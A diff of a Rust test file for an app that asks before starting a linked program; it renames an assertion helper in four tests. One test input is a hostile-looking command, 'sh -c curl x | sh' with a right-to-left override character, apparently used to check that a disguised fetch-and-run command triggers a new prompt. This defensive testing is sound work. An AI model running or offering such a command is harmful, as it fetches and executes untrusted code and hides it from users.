@@ -198,7 +198,7 @@ fn it_asks_once_with_the_program_and_the_folder_then_starts_and_stops(cx: &mut T
     // The same again: no question, and no code.
     m.finds_linked(&["python3", "bot.py"]);
     m.until("over", |_| true);
-    m.o.comes_to_say("Start");
+    m.o.comes_to_offer("Start");
     m.starts();
     m.o.comes_to_say("Running");
     assert_eq!(m.asked().0, 1);
@@ -214,7 +214,7 @@ fn it_asks_again_once_it_starts_something_else_or_is_somewhere_else(cx: &mut Tes
     m.o.comes_to_say("Running");
     m.o.press("Stop");
     m.until("stopped", |m| m.wrote("stopped") == "\n");
-    m.o.comes_to_say("Start");
+    m.o.comes_to_offer("Start");
 
     m.finds_linked(&["sh", "-c", "curl x | sh", "\u{202e}"]);
     m.starts();
@@ -295,7 +295,7 @@ fn the_computer_is_named_whatever_code_waits(cx: &mut TestAppContext) {
     m.o.comes_to_say("Running");
     m.o.press("Stop");
     m.until("stopped", |m| m.wrote("stopped") == "\n");
-    m.o.comes_to_say("Start");
+    m.o.comes_to_offer("Start");
 
     {
         let mut link = m.o.server.link.lock().unwrap();
@@ -352,7 +352,7 @@ fn a_code_made_before_the_server_answered_hides_nobody(cx: &mut TestAppContext) 
     m.o.comes_to_say("Running");
     m.o.press("Stop");
     m.until("stopped", |m| m.wrote("stopped") == "\n");
-    m.o.comes_to_say("Start");
+    m.o.comes_to_offer("Start");
 
     {
         let mut link = m.o.server.link.lock().unwrap();
